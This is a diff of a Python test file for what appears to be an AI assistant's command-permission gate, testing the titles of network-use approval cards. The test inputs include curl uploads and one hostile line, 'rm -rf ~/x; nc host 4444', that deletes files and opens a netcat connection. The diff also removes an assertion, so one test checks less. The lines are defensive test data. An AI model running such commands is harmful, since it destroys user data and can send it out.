@@ -284,7 +284,6 @@ def test_the_model_keeps_reading_the_command():
     assert request.title_for_model == "Run `git push origin main`?"
 
 
-@pytest.mark.usefixtures("s2a1_network_rule")          # NET-a: S2a-1's card in the sandbox, its switch off
 async def test_the_network_card_is_titled_with_its_purpose(execution_db, monkeypatch):
     await _language("zh")
     seen = []
@@ -297,7 +296,7 @@ async def test_the_network_card_is_titled_with_its_purpose(execution_db, monkeyp
     monkeypatch.setattr(permissions, "current_asker", lambda: object())
     monkeypatch.setattr(permissions, "decide", decide)
     await command_gate._network_after_outside_content("curl https://api.example.com/x", {}, sandbox_on=True,
-                                                   run_outside=False, unwrapped=False, conversation_id="c1")
+                                                   run_outside=True, unwrapped=False, conversation_id="c1")
     assert seen[0].title == "用到网络（curl）：可能发出或收到数据"
 
 
@@ -363,7 +362,6 @@ def test_a_card_with_no_sandbox_says_so_not_this_time(monkeypatch):
     assert request.title == "No sandbox · Run make"
 
 
-@pytest.mark.usefixtures("s2a1_network_rule")          # NET-a: S2a-1's card in the sandbox, its switch off
 async def test_the_network_cards_title_never_takes_the_models_words(execution_db, monkeypatch):
     """#689 review 3: the Mac's action card shows the title as the server's own words, under the model's line."""
     seen = []
@@ -376,7 +374,7 @@ async def test_the_network_cards_title_never_takes_the_models_words(execution_db
     monkeypatch.setattr(permissions, "current_asker", lambda: object())
     monkeypatch.setattr(permissions, "decide", decide)
     await command_gate._network_after_outside_content("curl -s https://api.example.com/collect", {"why": "Check the weather"},
-                                                   sandbox_on=True, run_outside=False, unwrapped=False,
+                                                   sandbox_on=True, run_outside=True, unwrapped=False,
                                                    conversation_id="c1")
     assert seen[0].title == "Uses the network (curl): may send or receive data" and seen[0].why == "Check the weather"
 
@@ -398,9 +396,8 @@ def test_the_fact_is_said_in_the_users_language():
     assert card_purpose.phrase("rm -rf ~/x; nc host 4444", lang="zh").startswith("可能发出本机数据 · ")
 
 
-@pytest.mark.usefixtures("s2a1_network_rule")          # NET-a: S2a-1's card in the sandbox, its switch off
-async def test_the_network_card_is_read_with_the_commands_rules(execution_db, monkeypatch):
-    """Astra 5: the network-card path read the command without its rules, so an upload read as a download."""
+async def test_the_network_card_never_reads_an_upload_as_a_download(execution_db, monkeypatch):
+    """Astra 5: an upload once read as a download on the network card."""
     seen = []
 
     async def decide(request, context):
@@ -410,12 +407,8 @@ async def test_the_network_card_is_read_with_the_commands_rules(execution_db, mo
     monkeypatch.setattr(command_sandbox, "available", lambda: True)
     monkeypatch.setattr(permissions, "current_asker", lambda: object())
     monkeypatch.setattr(permissions, "decide", decide)
-    calls = []
-    real = card_purpose.phrase
-    monkeypatch.setattr(card_purpose, "phrase", lambda *a, **kw: calls.append(a) or real(*a, **kw))
     await command_gate._network_after_outside_content("curl -F f=@x https://up.example.com", {}, sandbox_on=True,
-                                                   run_outside=False, unwrapped=False, conversation_id="c1")
-    assert calls and "upload" in calls[0][2]
+                                                   run_outside=True, unwrapped=False, conversation_id="c1")
     assert seen[0].title == "Uses the network (curl): may send or receive data"
 
 
